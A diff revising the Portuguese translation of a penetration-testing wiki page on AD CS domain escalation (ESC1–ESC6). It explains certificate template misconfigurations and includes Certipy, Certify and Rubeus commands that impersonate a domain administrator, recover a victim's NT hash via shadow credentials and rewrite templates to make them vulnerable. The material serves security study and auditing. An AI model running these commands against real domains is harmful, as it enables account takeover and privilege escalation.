@@ -1,48 +1,48 @@
-# Escalada de Domínio do AD CS
+# <span class="translation-source-anchor" id="ad-cs-domain-escalation"></span>Escalonamento de domínio do AD CS
 
 {{#include ../../../banners/hacktricks-training.md}}
 
 
-**Este é um resumo das seções sobre técnicas de escalada das publicações:**
+**Este é um resumo das seções sobre técnicas de escalonamento nas publicações:**
 
 - [https://specterops.io/wp-content/uploads/sites/3/2022/06/Certified_Pre-Owned.pdf](https://specterops.io/wp-content/uploads/sites/3/2022/06/Certified_Pre-Owned.pdf)<sup>[[6]](#references)</sup>
 - [https://research.ifcr.dk/certipy-4-0-esc9-esc10-bloodhound-gui-new-authentication-and-request-methods-and-more-7237d88061f7](https://research.ifcr.dk/certipy-4-0-esc9-esc10-bloodhound-gui-new-authentication-and-request-methods-and-more-7237d88061f7)<sup>[[7]](#references)</sup>
 - [https://github.com/ly4k/Certipy](https://github.com/ly4k/Certipy)
 
-## Modelos de certificado mal configurados - ESC1
+## <span class="translation-source-anchor" id="misconfigured-certificate-templates---esc1"></span>Modelos de certificado mal configurados - ESC1
 
-### Explicação
+### <span class="translation-source-anchor" id="explanation"></span>Explicação
 
-### Explicação sobre modelos de certificado mal configurados - ESC1
+### <span class="translation-source-anchor" id="misconfigured-certificate-templates---esc1-explained"></span>Modelos de certificado mal configurados - explicação do ESC1
 
-- **A CA Empresarial concede direitos de inscrição a usuários com poucos privilégios.**
-- **Não é necessária a aprovação do gerente.**
+- **A CA corporativa concede direitos de inscrição a usuários com poucos privilégios.**
+- **Não é necessária aprovação do gerente.**
 - **Não são necessárias assinaturas de pessoal autorizado.**
 - **Os descritores de segurança nos modelos de certificado são permissivos demais, permitindo que usuários com poucos privilégios obtenham direitos de inscrição.**
-- **Os modelos de certificado estão configurados para definir EKUs que facilitam a autenticação:**
-  - São incluídos identificadores de Uso Avançado de Chave (EKU), como Autenticação de Cliente (OID 1.3.6.1.5.5.7.3.2), Autenticação de Cliente PKINIT (1.3.6.1.5.2.3.4), Logon com Cartão Inteligente (OID 1.3.6.1.4.1.311.20.2.2), Qualquer Finalidade (OID 2.5.29.37.0) ou nenhum EKU (SubCA).
+- **Os modelos de certificado são configurados para definir EKUs que facilitam a autenticação:**
+  - São incluídos identificadores de Uso Estendido de Chave (EKU), como Autenticação de Cliente (OID 1.3.6.1.5.5.7.3.2), Autenticação de Cliente PKINIT (1.3.6.1.5.2.3.4), Logon de Cartão Inteligente (OID 1.3.6.1.4.1.311.20.2.2), Qualquer Finalidade (OID 2.5.29.37.0) ou nenhum EKU (SubCA).
 - **O modelo permite que os solicitantes incluam um subjectAltName na Solicitação de Assinatura de Certificado (CSR):**
-  - Se presente, o Active Directory (AD) prioriza o subjectAltName (SAN) de um certificado para verificar a identidade. Isso significa que, ao especificar o SAN em uma CSR, é possível solicitar um certificado para se passar por qualquer usuário (por exemplo, um administrador de domínio). A possibilidade de o solicitante especificar um SAN é indicada no objeto AD do modelo de certificado pela propriedade `mspki-certificate-name-flag`. Essa propriedade é uma máscara de bits, e a presença da flag `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` permite que o solicitante especifique o SAN.
+  - Se estiver presente, o Active Directory (AD) prioriza o subjectAltName (SAN) do certificado para verificar a identidade. Isso significa que, ao especificar o SAN em uma CSR, é possível solicitar um certificado para se passar por qualquer usuário (por exemplo, um administrador de domínio). A possibilidade de o solicitante especificar um SAN é indicada no objeto AD do modelo de certificado por meio da propriedade `mspki-certificate-name-flag`. Essa propriedade é uma máscara de bits, e a presença do sinalizador `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` permite que o solicitante especifique o SAN.
 
 > [!CAUTION]
-> Essas configurações identificam um possível modelo ESC1, não um caminho de impersonação concluído. Verifique se a entidade principal alvo pode se inscrever em uma CA que publique o modelo, se a inscrição na CA é permitida e se o certificado emitido atende às regras de mapeamento forte de SID do endpoint de autenticação. KDCs atuais com patches podem rejeitar um UPN solicitado quando o SID do certificado não corresponde ao alvo; consulte as [orientações de mapeamento de certificados da Microsoft](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers).
+> Essas configurações identificam um modelo candidato a ESC1, não uma via de personificação concluída. Verifique se a entidade principal alvo pode se inscrever em uma CA que publica o modelo, se a inscrição na CA é permitida e se o certificado emitido atende às regras rigorosas de mapeamento de SID do endpoint de autenticação. KDCs atualizados podem rejeitar um UPN solicitado quando o SID do certificado não corresponde ao alvo; consulte [as orientações da Microsoft sobre mapeamento de certificados](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers).
 
-Os direitos de inscrição concedidos a **Domain Computers** podem tornar elegível uma identidade de computador criada em etapas, mesmo quando o usuário original não pode se inscrever. Avalie separadamente os direitos da entidade principal do computador. Verifique `msPKI-Minimal-Key-Size` antes de fazer uma solicitação: um modelo que exige chaves RSA de 4096 bits rejeitará a chave padrão de 2048 bits do cliente. Um SID alvo fornecido na solicitação pode resolver uma incompatibilidade de SID somente quando a CA e o KDC aceitarem o certificado resultante e seu mapeamento; nem as flags do modelo nem uma ACE de Enroll, por si só, comprovam isso.
+Direitos de inscrição concedidos a **Computadores do Domínio** podem tornar uma identidade de computador preparada elegível, mesmo quando o usuário original não pode se inscrever. Avalie separadamente os direitos da entidade principal do computador. Verifique `msPKI-Minimal-Key-Size` antes de fazer uma solicitação: um modelo que exige chaves RSA de 4096 bits rejeita o padrão de 2048 bits do cliente. Um SID alvo fornecido na solicitação pode resolver uma incompatibilidade de SID somente quando a CA e o KDC aceitam o certificado resultante e seu mapeamento; nem os sinalizadores do modelo nem uma ACE de inscrição, por si só, comprovam isso.
 
-Esse recurso às vezes é habilitado para permitir a geração sob demanda de certificados HTTPS ou de host por produtos ou serviços de implantação, ou por falta de entendimento.
+Às vezes, esse recurso é habilitado para permitir a geração sob demanda de certificados HTTPS ou de host por produtos ou serviços de implantação, ou por falta de compreensão.
 
-Observa-se que criar um certificado com essa opção gera um aviso. Isso não acontece quando um modelo de certificado existente (como o modelo `WebServer`, que tem `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` habilitada) é duplicado e depois modificado para incluir um OID de autenticação.<sup>[[6]](#references)</sup>
+Observa-se que criar um certificado com esta opção gera um aviso, o que não acontece quando um modelo de certificado existente (como o modelo `WebServer`, que tem `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` habilitado) é duplicado e depois modificado para incluir um OID de autenticação.<sup>[[6]](#references)</sup>
 
-### Abuso
+### <span class="translation-source-anchor" id="abuse"></span>Abuso
 
-Para **encontrar modelos de certificado vulneráveis**, você pode executar:
+Para **encontrar modelos de certificado vulneráveis** , pode executar:
 
 ```bash
 Certify.exe find /vulnerable
 certipy find -username john@corp.local -password Passw0rd -dc-ip 172.16.126.128
 ```
 
-Para **explorar essa vulnerabilidade e se passar por um administrador**, seria possível executar:
+Para **explorar esta vulnerabilidade e fazer-se passar por um administrador** , pode executar:
 
 ```bash
 # Impersonate by setting SAN to a target principal (UPN or sAMAccountName)
@@ -60,7 +60,7 @@ certipy req -username john@corp.local -password Passw0rd! -target-ip ca.corp.loc
   -template 'ESC1' -upn 'administrator@corp.local'
 ```
 
-Então, você pode converter o certificado gerado para o formato **`.pfx`** e usá-lo para se autenticar novamente usando Rubeus ou certipy:<sup>[[5]](#references)</sup>
+Em seguida, pode converter o **certificado gerado para o formato `.pfx`** e utilizá-lo para **se autenticar novamente com o Rubeus ou o certipy** :<sup>[[5]](#references)</sup>
 
 ```bash
 Rubeus.exe asktgt /user:localdomain /certificate:localadmin.pfx /password:password123! /ptt
@@ -69,67 +69,67 @@ certipy auth -pfx 'administrator.pfx' -username 'administrator' -domain 'corp.lo
 
 Os binários do Windows "Certreq.exe" e "Certutil.exe" podem ser usados para gerar o PFX: https://gist.github.com/b4cktr4ck2/95a9b908e57460d9958e8238f85ef8ee
 
-A enumeração dos modelos de certificado no esquema de configuração da floresta do AD, especificamente daqueles que não exigem aprovação nem assinaturas, que possuem um EKU de Client Authentication ou Smart Card Logon e que têm a flag `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` habilitada, pode ser realizada executando a seguinte consulta LDAP:
+A enumeração dos modelos de certificado no esquema de configuração da floresta do AD, especificamente daqueles que não exigem aprovação nem assinaturas e que possuem um EKU de Autenticação de Cliente ou de Início de Sessão com Cartão Inteligente, e que têm o sinalizador `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` habilitado, pode ser efetuada executando a seguinte consulta LDAP:
 
 ```
 (&(objectclass=pkicertificatetemplate)(!(mspki-enrollmentflag:1.2.840.113556.1.4.804:=2))(|(mspki-ra-signature=0)(!(mspki-rasignature=*)))(|(pkiextendedkeyusage=1.3.6.1.4.1.311.20.2.2)(pkiextendedkeyusage=1.3.6.1.5.5.7.3.2)(pkiextendedkeyusage=1.3.6.1.5.2.3.4)(pkiextendedkeyusage=2.5.29.37.0)(!(pkiextendedkeyusage=*)))(mspkicertificate-name-flag:1.2.840.113556.1.4.804:=1))
 ```
 
-## Modelos de Certificado Mal Configurados - ESC2
+## <span class="translation-source-anchor" id="misconfigured-certificate-templates---esc2"></span>Modelos de certificado mal configurados - ESC2
 
-### Explicação
+### <span class="translation-source-anchor" id="explanation-1"></span>Explicação
 
-O segundo cenário de abuso é uma variação do primeiro:
+O segundo cenário de exploração é uma variação do primeiro:
 
-1. A Enterprise CA concede direitos de inscrição a usuários com poucos privilégios.
-2. O requisito de aprovação do gerente está desativado.
-3. A necessidade de assinaturas autorizadas foi omitida.
-4. Um descritor de segurança excessivamente permissivo no modelo de certificado concede direitos de inscrição de certificados a usuários com poucos privilégios.
-5. **O modelo de certificado está definido para incluir o EKU Any Purpose ou nenhum EKU.**
+1. A CA Empresarial concede direitos de inscrição a utilizadores com poucos privilégios.
+2. O requisito de aprovação do gestor está desativado.
+3. O requisito de assinaturas autorizadas é omitido.
+4. Um descritor de segurança demasiado permissivo no modelo de certificado concede direitos de inscrição de certificados a utilizadores com poucos privilégios.
+5. **O modelo de certificado está definido para incluir o EKU Qualquer Finalidade ou nenhum EKU.**
 
-O **EKU Any Purpose** permite que um atacante obtenha um certificado para **qualquer finalidade**, incluindo autenticação de cliente, autenticação de servidor, assinatura de código etc. A mesma **técnica usada para ESC3** pode ser empregada para explorar esse cenário.
+O **EKU Qualquer Finalidade** permite que um atacante obtenha um certificado para **qualquer finalidade**, incluindo autenticação de cliente, autenticação de servidor, assinatura de código, etc. A mesma **técnica utilizada para ESC3** pode ser empregada para explorar este cenário.
 
-Certificados **sem EKUs**, que atuam como certificados de CA subordinada, podem ser explorados para **qualquer finalidade** e **também podem ser usados para assinar novos certificados**. Portanto, um atacante poderia especificar EKUs ou campos arbitrários nos novos certificados usando um certificado de CA subordinada.
+Os certificados **sem EKUs**, que funcionam como certificados de CA subordinada, podem ser explorados para **qualquer finalidade** e também podem **ser usados para assinar novos certificados**. Assim, um atacante poderia especificar EKUs ou campos arbitrários nos novos certificados utilizando um certificado de CA subordinada.
 
-No entanto, os novos certificados criados para **autenticação de domínio** não funcionarão se a CA subordinada não for confiável pelo objeto **`NTAuthCertificates`**, que é a configuração padrão. Ainda assim, um atacante pode criar **novos certificados com qualquer EKU** e valores arbitrários. Eles poderiam ser potencialmente **abusados** para uma ampla variedade de finalidades (por exemplo, assinatura de código, autenticação de servidor etc.) e poderiam ter implicações significativas para outros aplicativos na rede, como SAML, AD FS ou IPSec.<sup>[[6]](#references)</sup>
+No entanto, os novos certificados criados para **autenticação de domínio** não funcionarão se a CA subordinada não for confiável pelo objeto **`NTAuthCertificates`** , que é a configuração predefinida. Ainda assim, um atacante pode criar **novos certificados com qualquer EKU** e valores de certificado arbitrários. Estes podem ser potencialmente **explorados** para uma ampla variedade de finalidades (por exemplo, assinatura de código, autenticação de servidor, etc.) e podem ter implicações significativas para outras aplicações na rede, como SAML, AD FS ou IPSec.<sup>[[6]](#references)</sup>
 
-Para enumerar modelos que correspondam a esse cenário no esquema de configuração da Floresta do AD, é possível executar a seguinte consulta LDAP:
+Para enumerar os modelos que correspondem a este cenário no esquema de configuração da floresta do AD, pode executar a seguinte consulta LDAP:
 
 ```
 (&(objectclass=pkicertificatetemplate)(!(mspki-enrollmentflag:1.2.840.113556.1.4.804:=2))(|(mspki-ra-signature=0)(!(mspki-rasignature=*)))(|(pkiextendedkeyusage=2.5.29.37.0)(!(pkiextendedkeyusage=*))))
 ```
 
-## Modelos de Agente de Inscrição mal configurados - ESC3
+## <span class="translation-source-anchor" id="misconfigured-enrolment-agent-templates---esc3"></span>Modelos de agente de inscrição mal configurados - ESC3
 
-### Explicação
+### <span class="translation-source-anchor" id="explanation-2"></span>Explicação
 
-Este cenário é como o primeiro e o segundo, mas **abusando** de um **EKU diferente** (Certificate Request Agent) e de **2 modelos diferentes** (portanto, há 2 conjuntos de requisitos),
+Este cenário é semelhante ao primeiro e ao segundo, mas **abusando** de uma **EKU diferente** (Agente de Solicitação de Certificado) e de **2 modelos diferentes** (portanto, há 2 conjuntos de requisitos),
 
-O **EKU Certificate Request Agent** (OID 1.3.6.1.4.1.311.20.2.1), conhecido como **Enrollment Agent** na documentação da Microsoft, permite que uma entidade **solicite** um **certificado** em **nome de outro usuário**.
+A **EKU de Agente de Solicitação de Certificado** (OID 1.3.6.1.4.1.311.20.2.1), conhecida como **Agente de Inscrição** na documentação da Microsoft, permite que uma entidade **solicite** um **certificado** **em nome de outro usuário**.
 
 O **“agente de inscrição”** solicita um **modelo** desse tipo e usa o **certificado resultante para coassinar uma CSR em nome do outro usuário**. Em seguida, **envia** a **CSR coassinada** à CA, solicitando um **modelo** que **permita “solicitar em nome de”**, e a CA responde com um **certificado pertencente ao “outro” usuário**.<sup>[[6]](#references)</sup>
 
 **Requisitos 1:**
 
-- A Enterprise CA concede direitos de inscrição a usuários com poucos privilégios.
-- O requisito de aprovação do gerente não está configurado.
-- Não há requisito de assinaturas autorizadas.
+- A CA corporativa concede direitos de inscrição a usuários com poucos privilégios.
+- A exigência de aprovação do gerente foi omitida.
+- Não há exigência de assinaturas autorizadas.
 - O descritor de segurança do modelo de certificado é excessivamente permissivo, concedendo direitos de inscrição a usuários com poucos privilégios.
-- O modelo de certificado inclui o EKU Certificate Request Agent, permitindo solicitar outros modelos de certificado em nome de outras entidades.
+- O modelo de certificado inclui a EKU de Agente de Solicitação de Certificado, permitindo solicitar outros modelos de certificado em nome de outras entidades.
 
 **Requisitos 2:**
 
-- A Enterprise CA concede direitos de inscrição a usuários com poucos privilégios.
+- A CA corporativa concede direitos de inscrição a usuários com poucos privilégios.
 - A aprovação do gerente é ignorada.
-- Um modelo de destino da versão 1 pode aceitar um agente de inscrição sem os controles mais recentes e granulares de política de emissão; para a versão 2 ou mais recente, avalie os requisitos de emissão de política de aplicação e as assinaturas autorizadas, em vez de excluir o modelo apenas com base na versão.
-- Um EKU definido no modelo de certificado permite a autenticação no domínio.
+- Um modelo de destino da versão 1 pode aceitar um agente de inscrição sem os controles granulares mais recentes de política de emissão; para a versão 2 ou posterior, avalie os requisitos de emissão da política de aplicação e as assinaturas autorizadas, em vez de excluir o modelo apenas com base na versão.
+- Uma EKU definida no modelo de certificado permite a autenticação no domínio.
 - As restrições para agentes de inscrição não são aplicadas na CA.
 
-O modelo de destino também deve ser publicado pela CA escolhida, permitir que a conta de destino faça a inscrição e oferecer suporte ao uso pretendido de autenticação no domínio. Verifique os atributos de assunto/SAN exigidos nessa conta; por exemplo, um modelo que cria um assunto a partir do email no AD não pode emitir um certificado para uma conta sem o valor `mail` exigido. Um certificado de agente, por si só, não satisfaz esses requisitos do modelo de destino.
+O modelo de destino também deve ser publicado pela CA escolhida, permitir que a conta de destino se inscreva e oferecer suporte ao uso pretendido para autenticação no domínio. Verifique os atributos de assunto/SAN exigidos nessa conta; por exemplo, um modelo que cria um assunto usando o endereço de e-mail do AD não pode emitir um certificado para uma conta sem o valor `mail` exigido. Um certificado de agente, por si só, não atende a esses requisitos do modelo de destino.
 
-### Abuso
+### <span class="translation-source-anchor" id="abuse-1"></span>Abuso
 
-Você pode usar [**Certify**](https://github.com/GhostPack/Certify) ou [**Certipy**](https://github.com/ly4k/Certipy) para abusar deste cenário:<sup>[[4]](#references)</sup>
+Você pode usar [**Certify**](https://github.com/GhostPack/Certify) ou [**Certipy**](https://github.com/ly4k/Certipy) para explorar esse cenário:<sup>[[4]](#references)</sup>
 
 ```bash
 # Request an enrollment agent certificate
@@ -145,13 +145,13 @@ certipy req -username john@corp.local -password Pass0rd! -target-ip ca.corp.loca
 Rubeu.exe asktgt /user:CORP\itadmin /certificate:itadminenrollment.pfx /password:asdf
 ```
 
-Os **usuários** autorizados a **obter** um **certificado de agente de inscrição**, os modelos nos quais os **agentes** de inscrição têm permissão para se inscrever e as **contas** em nome das quais o agente de inscrição pode atuar podem ser restringidos pelas CAs empresariais. Isso é feito abrindo o snap-in `certsrc.msc`, **clicando com o botão direito do mouse na CA**, **clicando em Properties** e, em seguida, **navegando** até a aba “Enrollment Agents”.
+As CAs corporativas podem restringir os **usuários** autorizados a **obter** um **certificado de agente de inscrição**, os modelos nos quais os **agentes** de inscrição podem se inscrever e as **contas** em nome das quais o agente de inscrição pode atuar. Isso é feito abrindo o `certsrc.msc` **snap-in**, **clicando com o botão direito na CA**, **clicando em Propriedades** e, em seguida, **navegando** até a guia “Agentes de inscrição”.
 
-No entanto, observa-se que a configuração **padrão** das CAs é “**Do not restrict enrollment agents**”. Quando os administradores habilitam a restrição de agentes de inscrição, definindo-a como “Restrict enrollment agents”, a configuração padrão continua extremamente permissiva. Ela permite que **Everyone** se inscreva em todos os modelos como qualquer pessoa.
+No entanto, observa-se que a configuração **padrão** das CAs é “**Não restringir agentes de inscrição**”. Quando os administradores habilitam a restrição de agentes de inscrição, definindo-a como “Restringir agentes de inscrição”, a configuração padrão continua extremamente permissiva. Ela permite que **Todos** se inscrevam em todos os modelos como qualquer pessoa.
 
-### PoCs de PowerShell exclusivos do Windows com Certi-Bhai
+### <span class="translation-source-anchor" id="windows-only-powershell-pocs-with-certi-bhai"></span>PoCs do PowerShell exclusivos do Windows com Certi-Bhai
 
-[**Certi-Bhai**](https://github.com/incredibleindishell/Certi-Bhai) explora ESC1 e ESC2/ESC3 sem Certify ou Certipy. Seus scripts criam uma chave RSA exportável de 2048 bits com a API COM `X509Enrollment`, criam uma solicitação PKCS#10, descobrem o primeiro `pKIEnrollmentService` por LDAP, enviam a solicitação por meio de `CertificateAuthority.Request`, instalam a resposta em `Cert:\CurrentUser\My` e exportam um PFX codificado em Base64. O script ESC1 adiciona um SAN UPN escolhido pelo atacante (`XCN_CERT_ALT_NAME_USER_PRINCIPLE_NAME`, valor `0xb`), enquanto os scripts ESC2/ESC3 usam o primeiro certificado para assinar uma solicitação PKCS#7 em nome de outra pessoa.<sup>[[27]](#references)</sup>
+[**Certi-Bhai**](https://github.com/incredibleindishell/Certi-Bhai) demonstra ESC1 e ESC2/ESC3 sem Certify ou Certipy. Os scripts criam uma chave RSA de 2048 bits exportável com a API COM `X509Enrollment`, criam uma solicitação PKCS#10, descobrem o primeiro `pKIEnrollmentService` por LDAP e a enviam por meio de `CertificateAuthority.Request`, instalam a resposta em `Cert:\CurrentUser\My` e exportam um PFX codificado em Base64. O script ESC1 adiciona um SAN UPN escolhido pelo invasor (`XCN_CERT_ALT_NAME_USER_PRINCIPLE_NAME`, valor `0xb`), enquanto os scripts ESC2/ESC3 usam o primeiro certificado para assinar uma solicitação PKCS#7 em nome de outra pessoa.<sup>[[27]](#references)</sup>
 
 ```powershell
 # ESC1: supply the identity in the subject and UPN SAN
@@ -169,48 +169,48 @@ Os scripts exibem o Base64 do **PFX**, que inclui a chave privada, para uso dire
 Rubeus.exe asktgt /user:administrator /certificate:<BASE64_PFX> /password:PfxPass! /nowrap
 ```
 
-## Controle de Acesso Vulnerável a Modelos de Certificado - ESC4
+## <span class="translation-source-anchor" id="vulnerable-certificate-template-access-control---esc4"></span>Controle de acesso vulnerável a modelos de certificado - ESC4
 
-### **Explicação**
+### <span class="translation-source-anchor" id="explanation-3"></span>**Explicação**
 
-O **descritor de segurança** em **modelos de certificado** define as **permissões** que **principais do AD** específicos possuem em relação ao modelo.
+O **descritor de segurança** dos **modelos de certificado** define as **permissões** que **principais do AD** específicos possuem em relação ao modelo.
 
-Se um **atacante** possuir as **permissões** necessárias para **alterar** um **modelo** e **introduzir** qualquer **configuração incorreta explorável** descrita nas **seções anteriores**, poderá facilitar a escalada de privilégios.
+Se um **invasor** possuir as **permissões** necessárias para **alterar** um **modelo** e **introduzir** quaisquer **configurações incorretas exploráveis** descritas nas **seções anteriores**, será possível facilitar a elevação de privilégios.
 
-Entre as permissões relevantes aplicáveis a modelos de certificado estão:<sup>[[6]](#references)</sup>
+As permissões relevantes aplicáveis a modelos de certificado incluem:<sup>[[6]](#references)</sup>
 
-- **Owner:** Concede controle implícito sobre o objeto, permitindo a modificação de quaisquer atributos.
-- **FullControl:** Concede autoridade total sobre o objeto, incluindo a capacidade de alterar quaisquer atributos.
-- **WriteOwner:** Permite alterar o proprietário do objeto para um principal sob o controle do atacante.
-- **WriteDacl:** Permite ajustar os controles de acesso, potencialmente concedendo FullControl a um atacante.
-- **WriteProperty:** Autoriza a edição de quaisquer propriedades do objeto.
+- **Owner:** concede controle implícito sobre o objeto, permitindo modificar quaisquer atributos.
+- **FullControl:** concede autoridade total sobre o objeto, incluindo a capacidade de alterar quaisquer atributos.
+- **WriteOwner:** permite alterar o proprietário do objeto para um principal sob o controle do invasor.
+- **WriteDacl:** permite ajustar os controles de acesso, podendo conceder FullControl ao invasor.
+- **WriteProperty:** autoriza a edição de quaisquer propriedades do objeto.
 
-Revise também a DACL do contêiner `CN=Certificate Templates,CN=Public Key Services,CN=Services,...`. Uma ACE `CreateChild` aplicável, com escopo para a classe [`pKICertificateTemplate`](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adsc/db4b45f7-e57a-4ae1-9b8f-1b107b69d98c), ou controle total abrangente, pode permitir a criação de um novo objeto de modelo. A [documentação da Microsoft](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-wcce/9279abb2-3dfa-4631-845c-43c187ac4b44) informa que o contêiner armazena esses objetos de modelo. Verifique as ACEs de negação correspondentes e a herança antes de determinar se a criação é efetiva. A criação de um modelo, por si só, não emite um certificado: uma CA precisa publicá-lo, o principal solicitante precisa ter acesso de inscrição, e o certificado precisa ser associado à identidade pretendida no endpoint de autenticação.
+Verifique também a DACL do contêiner `CN=Certificate Templates,CN=Public Key Services,CN=Services,...`. Uma ACE `CreateChild` aplicável, cujo escopo seja a classe [`pKICertificateTemplate`](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adsc/db4b45f7-e57a-4ae1-9b8f-1b107b69d98c), ou o controle total amplo, é uma opção para criar um novo objeto de modelo. [A documentação da Microsoft](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-wcce/9279abb2-3dfa-4631-845c-43c187ac4b44) informa que o contêiner armazena esses objetos de modelo. Verifique as ACEs de negação correspondentes e a herança antes de decidir se a criação é efetiva. Um modelo criado não emite um certificado por si só: uma CA precisa publicá-lo, o principal solicitante precisa ter acesso para inscrição, e o certificado deve ser mapeado para a identidade pretendida no endpoint de autenticação.
 
-### Abuso
+### <span class="translation-source-anchor" id="abuse-2"></span>Abuso
 
-Para identificar principais com direitos de edição em modelos e outros objetos PKI, faça a enumeração com Certify:
+Para identificar principais com direitos de edição em modelos e outros objetos PKI, enumere usando Certify:
 
 ```bash
 Certify.exe find /showAllPermissions
 Certify.exe pkiobjects /domain:corp.local /showAdmins
 ```
 
-Um exemplo de privesc como o anterior:
+Um exemplo de escalonamento de privilégios semelhante ao anterior:
 
 <figure><img src="../../../images/image (814).png" alt=""><figcaption></figcaption></figure>
 
-ESC4 ocorre quando um usuário tem privilégios de gravação em um template de certificado. Isso pode, por exemplo, ser explorado para sobrescrever a configuração do template de certificado e torná-lo vulnerável a ESC1.
+ESC4 ocorre quando um usuário tem privilégios de gravação em um modelo de certificado. Isso pode, por exemplo, ser explorado para sobrescrever a configuração do modelo de certificado e torná-lo vulnerável a ESC1.
 
-Um template que já permite que o solicitante forneça o subject, mas tem apenas o uso Server Authentication, não é, por si só, um template de logon de usuário. Com direitos efetivos de controle do template, um atacante poderia alterar os EKUs de autenticação ou as políticas de aplicação antes de solicitar um certificado; [a Microsoft documenta a finalidade de login do Smartcard Logon EKU](https://learn.microsoft.com/en-us/windows-server/identity/ad-cs/certificate-template-concepts). Verifique se uma CA publica o template modificado, se o solicitante pode se inscrever, se os requisitos de aprovação/assinatura foram atendidos e se o certificado emitido é mapeado para a conta pretendida. Em particular, [controladores de domínio com patches e em Full Enforcement](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers) rejeitam certificados sem mapeamento forte; adicionar uma UPN de destino à solicitação não contorna esse requisito.
+Um modelo que já permite ao inscrito fornecer o sujeito, mas tem apenas o uso Autenticação de Servidor, não é, por si só, um modelo de logon de usuário. Com direitos efetivos de controle do modelo, um invasor poderia alterar os EKUs de autenticação ou as políticas de aplicativo antes de solicitar um certificado; [A Microsoft documenta a finalidade de entrada do EKU Smartcard Logon](https://learn.microsoft.com/en-us/windows-server/identity/ad-cs/certificate-template-concepts). Verifique se uma CA publica o modelo modificado, se o solicitante pode se inscrever, se os requisitos de aprovação/assinatura foram atendidos e se o certificado emitido é mapeado para a conta pretendida. Em particular, [controladores de domínio corrigidos no modo Full Enforcement](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers) rejeitam certificados sem mapeamento forte; adicionar uma UPN de destino a uma solicitação não contorna esse requisito.
 
-Como podemos ver no caminho acima, apenas `JOHNPC` tem esses privilégios, mas nosso usuário `JOHN` tem a nova edge `AddKeyCredentialLink` para `JOHNPC`. Como essa técnica está relacionada a certificados, também implementei esse ataque, conhecido como [Shadow Credentials](https://posts.specterops.io/shadow-credentials-abusing-key-trust-account-mapping-for-takeover-8ee1a53566ab).<sup>[[8]](#references)</sup> Aqui está uma pequena prévia do comando `shadow auto` do Certipy, usado para obter o hash NT da vítima.
+Como podemos ver no caminho acima, somente `JOHNPC` tem esses privilégios, mas nosso usuário `JOHN` tem a nova relação `AddKeyCredentialLink` com `JOHNPC`. Como essa técnica está relacionada a certificados, também implementei esse ataque, conhecido como [Credenciais Shadow](https://posts.specterops.io/shadow-credentials-abusing-key-trust-account-mapping-for-takeover-8ee1a53566ab).<sup>[[8]](#references)</sup> Aqui está uma pequena prévia do comando `shadow auto` do Certipy para recuperar o hash NT da vítima.
 
 ```bash
 certipy shadow auto 'corp.local/john:Passw0rd!@dc.corp.local' -account 'johnpc'
 ```
 
-**Certipy** pode sobrescrever a configuração de um template de certificado com um único comando. Por **padrão**, Certipy **sobrescreverá** a configuração para torná-la **vulnerável a ESC1**. Também podemos especificar o parâmetro **`-save-old` para salvar a configuração antiga**, o que será útil para **restaurar** a configuração após nosso ataque.
+O **Certipy** pode sobrescrever a configuração de um modelo de certificado com um único comando. Por **padrão**, o Certipy **sobrescreverá** a configuração para torná-la **vulnerável a ESC1**. Também podemos especificar o parâmetro **`-save-old` para salvar a configuração antiga**, o que será útil para **restaurar** a configuração após nosso ataque.
 
 ```bash
 # Make template vuln to ESC1
@@ -223,27 +223,27 @@ certipy req -username john@corp.local -password Passw0rd -ca corp-DC-CA -target 
 certipy template -username john@corp.local -password Passw0rd -template ESC4-Test -configuration ESC4-Test.json
 ```
 
-## Controle de Acesso a Objetos PKI Vulneráveis - ESC5
+## <span class="translation-source-anchor" id="vulnerable-pki-object-access-control---esc5"></span>Controle de acesso vulnerável a objetos PKI - ESC5
 
-### Explicação
+### <span class="translation-source-anchor" id="explanation-4"></span>Explicação
 
-A extensa rede de relações interconectadas baseadas em ACLs, que inclui vários objetos além dos templates de certificado e da autoridade de certificação, pode afetar a segurança de todo o sistema AD CS. Esses objetos, que podem afetar significativamente a segurança, incluem:
+A extensa rede de relações interconectadas baseadas em ACLs, que inclui vários objetos além dos modelos de certificado e da autoridade de certificação, pode afetar a segurança de todo o sistema AD CS. Esses objetos, que podem afetar significativamente a segurança, incluem:
 
 - O objeto de computador do AD do servidor da CA, que pode ser comprometido por mecanismos como S4U2Self ou S4U2Proxy.
 - O servidor RPC/DCOM do servidor da CA.
-- Qualquer objeto ou contêiner descendente do AD dentro do caminho específico do contêiner `CN=Public Key Services,CN=Services,CN=Configuration,DC=<DOMAIN>,DC=<COM>`. Esse caminho inclui, entre outros, contêineres e objetos como o contêiner Certificate Templates, o contêiner Certification Authorities, o objeto NTAuthCertificates e o Enrollment Services Container.
+- Qualquer objeto ou contêiner descendente do AD dentro do caminho específico do contêiner `CN=Public Key Services,CN=Services,CN=Configuration,DC=<DOMAIN>,DC=<COM>`. Esse caminho inclui, entre outros, contêineres e objetos como o contêiner Certificate Templates, o contêiner Certification Authorities, o objeto NTAuthCertificates e o contêiner Enrollment Services.
 
-A segurança do sistema PKI pode ser comprometida se um invasor com poucos privilégios conseguir controlar qualquer um desses componentes críticos.<sup>[[6]](#references)</sup>
+A segurança do sistema PKI pode ser comprometida se um invasor com poucos privilégios conseguir assumir o controle de qualquer um desses componentes críticos.<sup>[[6]](#references)</sup>
 
 ## EDITF_ATTRIBUTESUBJECTALTNAME2 - ESC6
 
-### Explicação
+### <span class="translation-source-anchor" id="explanation-5"></span>Explicação
 
